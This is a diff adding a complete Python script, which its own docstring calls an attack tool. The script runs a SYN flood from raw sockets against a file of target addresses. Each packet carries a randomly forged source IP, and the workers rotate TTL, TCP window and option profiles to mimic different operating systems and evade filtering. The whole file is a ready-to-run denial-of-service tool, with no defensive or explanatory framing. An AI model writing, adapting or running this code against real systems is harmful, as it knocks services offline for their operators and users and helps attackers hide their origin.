@@ -1,0 +1,88 @@
+#!/usr/bin/env python3
+"""Randomised source SYN flood from a raw socket, a second attack tool beside
+hping3. Each packet carries a fresh forged source. Every worker uses its own
+TTL, TCP window and TCP option order, which gives it the fingerprint of a
+different operating system.
+
+Usage: attack_raw_spoof targets_file duration_seconds [workers_per_target]
+The targets file has one address:port per line. Needs root.
+"""
+import os
+import random
+import socket
+import struct
+import sys
+import time
+
+# (ttl, window, tcp options) per stack profile.
+PROFILES = [
+    (64, 29200, b"\x02\x04\x05\xb4\x04\x02\x08\x0a\x00\x00\x00\x01\x00\x00\x00\x00\x01\x03\x03\x07"),
+    (128, 64240, b"\x02\x04\x05\xb4\x01\x03\x03\x08\x01\x01\x04\x02"),
+    (64, 65535, b"\x02\x04\x05\xb4\x01\x03\x03\x06\x04\x02\x08\x0a\x00\x00\x00\x01\x00\x00\x00\x00"),
+    (255, 4128, b"\x02\x04\x05\xb4"),
+    (117, 8192, b"\x02\x04\x05\xb4\x01\x03\x03\x02\x01\x01\x04\x02"),
+    (53, 5840, b""),
+]
+
+
+def checksum(data):
+    if len(data) % 2:
+        data += b"\x00"
+    total = sum(struct.unpack("!%dH" % (len(data) // 2), data))
+    total = (total >> 16) + (total & 0xFFFF)
+    total += total >> 16
+    return ~total & 0xFFFF
+
+
+def build(src, dst, dport, ttl, window, options):
+    sport = random.randint(1024, 65535)
+    tcp_len = 20 + len(options)
+    offset = (tcp_len // 4) << 4
+    tcp = struct.pack("!HHLLBBHHH", sport, dport, random.getrandbits(32), 0, offset, 0x02, window, 0, 0) + options
+    pseudo = socket.inet_aton(src) + socket.inet_aton(dst) + struct.pack("!BBH", 0, 6, len(tcp))
+    tcp = tcp[:16] + struct.pack("!H", checksum(pseudo + tcp)) + tcp[18:]
+    total = 20 + len(tcp)
+    ip = struct.pack("!BBHHHBBH4s4s", 0x45, 0, total, random.getrandbits(16), 0, ttl, 6, 0,
+                     socket.inet_aton(src), socket.inet_aton(dst))
+    ip = ip[:10] + struct.pack("!H", checksum(ip)) + ip[12:]
+    return ip + tcp
+
+
+def worker(dst, dport, profile, stop_at):
+    ttl, window, options = profile
+    sock = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_RAW)
+    sock.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
+    sent = 0
+    while time.time() < stop_at:
+        for _ in range(200):
+            src = socket.inet_ntoa(struct.pack("!I", random.getrandbits(32)))
+            sock.sendto(build(src, dst, dport, ttl, window, options), (dst, 0))
+            sent += 1
+    return sent
+
+
+def main():
+    targets_file = sys.argv[1]
+    duration = int(sys.argv[2])
+    per_target = int(sys.argv[3]) if len(sys.argv) > 3 else 1
+    targets = [t.strip() for t in open(targets_file) if t.strip()]
+    stop_at = time.time() + duration
+    pids = []
+    i = 0
+    for target in targets:
+        dst, dport = target.rsplit(":", 1)
+        for w in range(per_target):
+            profile = PROFILES[(i * 5 + w) % len(PROFILES)]
+            pid = os.fork()
+            if pid == 0:
+                worker(dst, int(dport), profile, stop_at)
+                os._exit(0)
+            pids.append(pid)
+        i += 1
+    print("Started %d raw source workers for %ds." % (len(pids), duration))
+    for pid in pids:
+        os.waitpid(pid, 0)
+
+
+if __name__ == "__main__":
+    main()
